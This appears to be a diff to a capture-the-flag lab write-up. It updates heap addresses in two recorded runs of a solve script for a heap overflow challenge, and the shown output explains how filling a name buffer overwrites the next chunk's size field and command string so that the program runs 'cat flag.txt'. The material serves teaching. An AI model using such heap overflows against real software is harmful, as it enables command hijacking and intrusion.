@@ -99,7 +99,7 @@ Output of the verified run:
 <!-- BEGIN demo-output s12 -->
 ```text
 $ python3 solves/s12_heap_overflow.py
-program says: chunks: name=0x385b62a0 cmd=0x385b62c0 (distance 32)
+program says: chunks: name=0x2e2182a0 cmd=0x2e2182c0 (distance 32)
 [*] Layout: name[0..23] | next chunk size field (0x21 = 0x20 | PREV_INUSE) | cmd data
     output: b"Hi AAAAAAAAAAAAAAAAAAAAAAAA, running scheduled job 'cat flag.txt'\nFLAG{overflow_into_the_next_chunk}\n"
 [+] FLAG: FLAG{overflow_into_the_next_chunk}
@@ -132,7 +132,7 @@ Output of the verified run:
 <!-- BEGIN demo-kali-output s12 -->
 ```text
 $ bash solves/s12_heap_overflow.sh
-chunks: name=0x2a3b62a0 cmd=0x2a3b62c0 (distance 32)
+chunks: name=0x143a72a0 cmd=0x143a72c0 (distance 32)
 Your name: Hi AAAAAAAAAAAAAAAAAAAAAAAA, running scheduled job 'cat flag.txt'
 FLAG{overflow_into_the_next_chunk}
 [+] FLAG: FLAG{overflow_into_the_next_chunk}
